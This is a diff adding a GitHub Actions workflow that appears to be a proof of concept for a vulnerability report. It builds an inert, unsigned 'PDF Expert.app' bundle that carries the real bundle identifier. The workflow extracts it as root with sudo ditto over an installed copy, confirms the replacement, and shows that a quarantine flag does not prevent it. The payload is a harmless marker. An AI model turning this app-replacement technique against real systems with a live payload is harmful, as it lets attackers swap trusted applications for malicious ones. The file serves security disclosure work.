@@ -1,0 +1,59 @@
+name: L3-E2E-runtime-v3
+on:
+  workflow_dispatch:
+jobs:
+  e2e:
+    runs-on: macos-latest
+    steps:
+      - name: Attacker bundle root-install E2E (High severity proof)
+        run: |
+          set -x
+          set +e
+          # ---- 1. attacker bundle (inert) ----
+          mkdir -p attacker-sim/"PDF Expert.app/Contents/MacOS"
+          echo "INERT_MARKER" > attacker-sim/"PDF Expert.app/Contents/MacOS/PDF Expert"
+          chmod +x attacker-sim/"PDF Expert.app/Contents/MacOS/PDF Expert"
+          printf '<?xml version="1.0" encoding="UTF-8"?>\n<!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "http://www.apple.com/DTDs/PropertyList-1.0.dtd">\n<plist version="1.0"><dict><key>CFBundleIdentifier</key><string>com.readdle.PDFExpert</string><key>CFBundleExecutable</key><string>PDF Expert</string></dict></plist>\n' > attacker-sim/"PDF Expert.app/Contents/Info.plist"
+          ( cd attacker-sim && zip -qry ../attacker-sim.zip "PDF Expert.app" )
+          ( codesign --verify --strict attacker-sim.zip 2>&1; echo "codesign-on-attacker rc=$?" ) || true
+
+          # ---- 2. legit app sudah ter-install (baseline) ----
+          mkdir -p /Applications/"PDF Expert.app/Contents/MacOS"
+          echo "LEGIT_MARKER_BEFORE" > /Applications/"PDF Expert.app/Contents/MacOS/PDF Expert"
+          chmod +x /Applications/"PDF Expert.app/Contents/MacOS/PDF Expert"
+          echo "BEFORE: $(cat /Applications/'PDF Expert.app/Contents/MacOS/PDF Expert')"
+
+          # ---- 3. installer-path root-extract (identik dengan AuthorizationExecuteWithPrivileges) ----
+          sudo /usr/bin/ditto -xk --sequesterRsrc "$(pwd)/attacker-sim.zip" /Applications/
+          echo "root-ditto rc=$?"
+
+          # ---- 4. bukti replace ----
+          AFTER=$(cat /Applications/"PDF Expert.app/Contents/MacOS/PDF Expert")
+          echo "AFTER: $AFTER"
+          [ "$AFTER" = "INERT_MARKER" ] && echo "VERDICT: ATTACKER_BUNDLE_ROOT_INSTALLED" || echo "VERDICT: FAIL"
+
+          # ---- 5. Gatekeeper timing: bundle tetap unsigned post-install ----
+          ( codesign --verify --strict /Applications/"PDF Expert.app" 2>&1; echo "post-install-codesign rc=$?" ) || true
+
+          # ---- 6. executable-nya bisa jalan (simulasi user double-click / LaunchServices) ----
+          OUT=$(/Applications/"PDF Expert.app/Contents/MacOS/PDF Expert" 2>&1); echo "exec-output: $OUT"
+
+          # ---- 7. quarantine behavior: zip DENGAN quarantine xattr pun tetap lolos ditto root ----
+          xattr -w com.apple.quarantine "0081;65000000;Safari;" attacker-sim.zip 2>/dev/null || true
+          xattr -l attacker-sim.zip
+          sudo /usr/bin/ditto -xk --sequesterRsrc "$(pwd)/attacker-sim.zip" /Applications/ 2>&1
+          echo "second root-ditto rc=$? (with quarantine xattr present)"
+          AFTER2=$(cat /Applications/"PDF Expert.app/Contents/MacOS/PDF Expert")
+          echo "AFTER2: $AFTER2"
+          xattr -l /Applications/"PDF Expert.app" 2>/dev/null || echo "no xattr on installed bundle"
+      - name: Save proof
+        if: always()
+        run: |
+          mkdir -p proof
+          ( xxd /Applications/"PDF Expert.app/Contents/MacOS/PDF Expert" | head -2 ) > proof/final_content.txt 2>&1 || true
+          ( xattr -l /Applications/"PDF Expert.app" ) > proof/installed_xattrs.txt 2>&1 || true
+      - uses: actions/upload-artifact@v4
+        if: always()
+        with:
+          name: l3-e2e-proof
+          path: proof/
